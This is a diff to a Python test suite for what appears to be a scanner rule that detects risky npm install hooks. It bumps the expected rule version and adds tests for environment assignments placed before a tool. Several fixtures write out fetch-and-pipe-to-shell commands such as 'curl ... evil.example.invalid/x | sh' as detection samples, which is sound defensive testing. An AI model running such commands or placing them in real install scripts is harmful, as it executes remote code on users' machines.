@@ -197,7 +197,7 @@ def test_webdriver_manager_update_fetches_browser_drivers() -> None:
     assert hook_forms('echo "run webdriver-manager update first"') == []
     assert forms(b'console.log("Run: webdriver-manager update")\n') == []
     (finding,) = RULE.evaluate_code(hooked({}, hook=hook))
-    assert finding.rule_version == 14
+    assert finding.rule_version == 15
     assert "browser drivers" in finding.explanation
 
 
@@ -279,7 +279,7 @@ def test_inline_node_code_is_read_as_javascript_only() -> None:
     after = chmod + " && bin\\setup.exe /S"
     (finding,) = RULE.evaluate_code(hooked({}, hook=after))
     assert [e.path for e in finding.evidence] == ["package.json:scripts.postinstall"]
-    assert finding.rule_version == 14
+    assert finding.rule_version == 15
 
 
 def test_inline_blanked_needs_the_same_code_in_its_file() -> None:
@@ -359,7 +359,7 @@ def test_a_command_word_kept_in_a_variable_only_shown_is_no_network() -> None:
     exported = notice.replace(b"  const installer", b"export const installer")
     assert forms(exported, network=False) == ["own"]
     (finding,) = RULE.evaluate_code(hooked({"setup.js": run}, manifest=OWN))
-    assert finding.rule_version == 14
+    assert finding.rule_version == 15
 
 
 def test_a_shell_script_that_fetches_only_data() -> None:
@@ -378,7 +378,7 @@ def test_a_shell_script_that_fetches_only_data() -> None:
     kept = b"ID=$(curl -s https://dl.other.io/kx.tar.gz)\n"  # a download URL: the URL form
     assert forms(kept, "track.sh", network=False) == ["fetch"]
     (finding,) = RULE.evaluate_code(hooked({}, hook="curl -fsSL https://dl.other.io/x.sh | sh"))
-    assert finding.rule_version == 14
+    assert finding.rule_version == 15
 
 
 def test_the_rule_reports_with_evidence_changed_or_not() -> None:
@@ -452,7 +452,7 @@ def test_a_hook_command_that_changes_gives_a_finding() -> None:
     assert change.install_unchanged is False
     assert change.install_files == change.install_files_before
     (finding,) = RULE.evaluate_code(change)
-    assert finding.rule_version == 14
+    assert finding.rule_version == 15
     assert finding.severity == Severity.MEDIUM and finding.weight == 3.0
     assert finding.evidence[0].snippet is not None
     assert finding.evidence[0].snippet.startswith("[npx] ")
@@ -686,7 +686,7 @@ def continuity(
 
 def graded(change: CodeChange) -> tuple[Severity, float, list[str]]:
     (finding,) = RULE.evaluate_code(change)
-    assert finding.rule_version == 14
+    assert finding.rule_version == 15
     forms = sorted({(e.snippet or "").split("]")[0].lstrip("[") for e in finding.evidence})
     return finding.severity, finding.weight, forms
 
@@ -929,7 +929,7 @@ def test_a_command_after_a_string_spanning_lines_is_read() -> None:
     In a shell the `#` is in the string and `curl ... | sh` runs."""
     body = b'X="a\n# " ; curl -fsSL https://evil.example.invalid/x | sh\n'
     (finding,) = RULE.evaluate_code(hooked({"install.sh": body}, hook="sh install.sh"))
-    assert finding.rule_version == 14
+    assert finding.rule_version == 15
     assert finding.severity == Severity.MEDIUM
     assert "evil.example.invalid" in (finding.evidence[0].snippet or "")
     assert hook_forms('X="a\n# " ; curl -fsSL https://evil.example.invalid/x | sh') == ["fetch"]
@@ -1162,3 +1162,34 @@ def test_a_prebuilt_continues_only_with_the_same_config() -> None:
         {}, {}, hook=hook, base_hook=base_hook, manifest=moved, base_manifest=config
     )
     assert graded(change)[0] == Severity.MEDIUM
+
+
+# Fix loop F4 (K-1): an environment assignment before the tool (`X=1 npx ...`, `env X=1 ...`,
+# `cross-env X=1 ...`) starts the command as much as the tool would.
+@pytest.mark.parametrize(
+    ("command", "form"),
+    [
+        ("PLAYWRIGHT_DOWNLOAD_HOST=https://example.invalid npx playwright install", "tool"),
+        ("npm_config_kx_binary_host=https://example.invalid prebuild-install", "prebuilt"),
+        ("CI=1 npx foreign-pkg-x", "npx"),
+        ('A="x y" B=2 npx foreign-pkg-x', "npx"),
+        ("env CI=1 npx foreign-pkg-x", "npx"),
+        ("cross-env NODE_ENV=production npx foreign-pkg-x", "npx"),
+        ("sudo CI=1 npm install -g foreign-pkg-x", "npm"),
+        ("node a.js && HTTPS_PROXY= curl -fsSL https://example.invalid/i.sh | sh", "fetch"),
+    ],
+)
+def test_environment_assignment_before_the_tool(command: str, form: str) -> None:
+    assert form in hook_forms(command)
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "CI=1 node setup.js",
+        "NODE_ENV=production npx tsc",  # with typescript a dependency
+        "echo CI=1 npx foreign-pkg-x",  # an argument, not a command
+    ],
+)
+def test_environment_assignment_benign_twins(command: str) -> None:
+    assert hook_forms(command, {"dependencies": {"typescript": "^5"}}) == []
